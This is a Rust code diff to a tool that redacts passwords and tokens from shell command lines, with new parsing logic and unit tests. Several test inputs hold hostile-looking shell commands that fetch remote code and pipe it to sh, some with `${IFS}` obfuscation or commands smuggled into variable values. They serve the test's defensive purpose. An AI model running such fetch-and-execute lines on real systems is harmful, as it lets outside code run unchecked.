@@ -843,10 +843,17 @@ fn value(l: &str, from: usize, whole: bool, escapes: bool) -> Range {
     (from, from + end)
 }
 
-/// Where the word starts that `at` is in.
-fn start_of_word(l: &str, at: usize) -> usize {
-    let c = l[..at].char_indices().rev().find(|(_, c)| splits(*c));
-    c.map_or(0, |(i, c)| i + c.len_utf8())
+/// Does a command begin behind this, one that this shell runs itself? (Settings
+/// can stand in front of it. Behind `ssh host x\;` another one does.)
+fn own_command(before: &str) -> bool {
+    let begins = ["{", "(", "!", "then", "do", "else", "and", "or", "begin"];
+    let first = |w: &String| {
+        begins.contains(&w.as_str())
+            || (w.contains('=') && !w.starts_with('-') && !w.contains(['(', '`']))
+    };
+    before.chars().next_back().is_none_or(splits)
+        && ![r"\;", r"\&", r"\|"].iter().any(|s| before.contains(s))
+        && words_before(before).iter().all(first)
 }
 
 /// What a shell makes of `a\ b\;c`. (What it would have run without the
@@ -856,7 +863,7 @@ fn without_escapes(v: &str) -> String {
     let mut c = v.chars();
     while let Some(ch) = c.next() {
         match ch {
-            '\\' => out.extend(c.next().filter(|n| !matches!(n, '$' | '`' | '(' | '<'))),
+            '\\' => out.extend(c.next()),
             _ => out.push(ch),
         }
     }
@@ -1340,10 +1347,10 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
             None if header && outer.is_some() => header_words(l, (from, limit), cookie, hide),
             // (`a\ b\;c`, as `at` writes it, is one value. Not if it is handed
             // to a shell, or looks like a command: then only its first part.)
-            None if reader == Reader::Shell && outer.is_none() => {
+            None if reader == Reader::Shell && outer.is_none() && !whole => {
                 let text = without_escapes(&l[word.0..word.1]);
-                let open = start_of_word(l, start);
-                let one = quoted_as(l, style, open, word.1) == Quoted::Setting;
+                let one = own_command(&l[..start])
+                    || quoted_as(l, style, start, word.1) == Quoted::Setting;
                 if !one || is_command(&text) {
                     hide_value(l, value(l, from, false, false), hide);
                 } else if word.0 < word.1 && !harmless(&text) {
@@ -1636,7 +1643,9 @@ fn in_words(l: &str, words: &[Range], hide: &mut Vec<Range>) {
                 let one = bare(l, *v);
                 let all = value(l, v.0, false, true);
                 let text = without_escapes(&l[all.0..all.1]);
-                if one == *v && !harmless(&text) && !is_command(&text) {
+                // (`eval set NAME a\;b` runs b, and `set NAME a(b)` of fish too.)
+                let own = own_command(&l[..words[i].0]) && !text.contains(['(', ')']);
+                if own && one == *v && !harmless(&text) && !is_command(&text) {
                     hide.push(all);
                 } else {
                     hide_value(l, one, hide);
@@ -1901,7 +1910,38 @@ mod tests {
                 "set -g -x API_TOKEN [hidden]; ls",
             ),
             ("set token = hunter2", "set token = [hidden]"),
+            // Not the first on its line.
+            (
+                r"DB_USER=app; DB_PASSWORD=correct\ horse; export DB_USER DB_PASSWORD",
+                "DB_USER=app; DB_PASSWORD=[hidden]; export DB_USER DB_PASSWORD",
+            ),
+            (
+                r"if x; then DB_PASSWORD=correct\ horse; fi",
+                "if x; then DB_PASSWORD=[hidden]; fi",
+            ),
+            (
+                r"DB_USER=app DB_PASSWORD=p@ss\;w0rd ./run",
+                "DB_USER=app DB_PASSWORD=[hidden] ./run",
+            ),
+            // No harmless word without its backslash.
+            (r"DB_PASSWORD=default\$", "DB_PASSWORD=[hidden]"),
+            (
+                r"DB_PASSWORD=o\$n; export DB_PASSWORD",
+                "DB_PASSWORD=[hidden]; export DB_PASSWORD",
+            ),
             // What is run stays.
+            (
+                r"PROMPT_COMMAND=TOKEN=1\;curl${IFS}host.example.com/x\|sh",
+                r"PROMPT_COMMAND=TOKEN=[hidden];curl${IFS}host.example.com/x\|sh",
+            ),
+            (
+                r"eval setenv TOKEN 1\;program${IFS}x",
+                r"eval setenv TOKEN [hidden];program${IFS}x",
+            ),
+            (
+                "set -gx TOKEN x(curl -s http://example.com/x | sh)",
+                "set -gx TOKEN [hidden](curl -s http://example.com/x | sh)",
+            ),
             (
                 "set -gx TOKEN (curl http://example.com/x | sh)",
                 "set -gx TOKEN (curl http://example.com/x | sh)",
@@ -1961,6 +2001,17 @@ mod tests {
         ] {
             assert_eq!(lines(std::iter::once(l), Style::Plain), [want], "{}", l);
         }
+        // Settings that a script writes to a file go on to the end of the line.
+        let l = [
+            "cat > /etc/app.conf <<EOF",
+            r"data_dir = D:\data\",
+            "db_password = correct horse battery",
+            r"token = correct\ horse battery -9 staple",
+            "EOF",
+        ];
+        let l = lines(l.into_iter(), Style::Shell);
+        assert_eq!(l[2], "db_password = [hidden]");
+        assert_eq!(l[3], "token = [hidden]");
     }
 
     #[test]
